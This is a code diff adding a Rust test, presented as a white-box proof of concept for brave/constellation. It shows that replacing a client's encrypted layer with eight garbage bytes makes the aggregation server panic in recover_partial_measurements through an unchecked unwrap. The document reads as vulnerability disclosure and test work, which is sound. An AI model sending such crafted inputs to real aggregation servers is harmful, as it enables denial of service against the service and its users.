@@ -1,0 +1,38 @@
+// White-box PoC: add this #[test] fn inside the existing
+// `#[cfg(test)] mod tests { ... }` block of brave/constellation's
+// src/internal.rs (commit 5812bad6a7dd871f8f83d3bfb29bb477831a3d85), then run:
+//   cargo test --lib internal::tests::poc_corrupted_encrypted_layer_panics_in_recover_partial_measurements -- --nocapture --exact
+// Observed: panics at src/internal.rs:444 inside recover_partial_measurements,
+// error: Serialization("Hit the end of buffer, expected more data")
+
+// ---- POC: client-crafted corrupted encrypted_layers[0] panics
+  // recover_partial_measurements via decrypt_next_layer().unwrap() ----
+  #[test]
+  #[should_panic(expected = "called `Result::unwrap()` on an `Err` value")]
+  fn poc_corrupted_encrypted_layer_panics_in_recover_partial_measurements() {
+    let threshold: u32 = 1;
+    let epoch = 0u8;
+    // A 2-layer measurement so there is exactly one `encrypted_layers` entry
+    // that the server must decrypt_next_layer() on after recovering layer 0.
+    let (_, mgs, keys) =
+      sample_client_measurement(&[1u8, 2u8], threshold, epoch);
+    let rand = sample_randomness(&mgs);
+    let mut nested_message =
+      NestedMessage::new(&mgs, &rand, &keys, &[], epoch).unwrap();
+
+    // An attacker fully controls the bytes they submit for encrypted_layers;
+    // `encrypted_layers` is a `pub` field of a `pub` struct, so this models
+    // exactly what a malicious client can put into their serialized
+    // `SerializableNestedMessage` (encrypted_layers: Vec<Vec<u8>>) before it
+    // is sent to the aggregation server's `api::server::aggregate()`.
+    // Here we just replace the legitimate ciphertext with 8 garbage bytes.
+    nested_message.encrypted_layers[0] = Ciphertext::from_bytes(&[0xAAu8; 8]);
+
+    let nms = vec![nested_message];
+    // This is exactly the call made by `api::server::aggregate()` when
+    // `num_layers >= 2`. It must not panic on attacker-controlled input;
+    // it currently does, via the unchecked `.unwrap()` in the
+    // `msg.decrypt_next_layer(key).unwrap();` line of this function.
+    let _ = recover_partial_measurements(&nms, epoch, threshold, 2);
+  }
+}
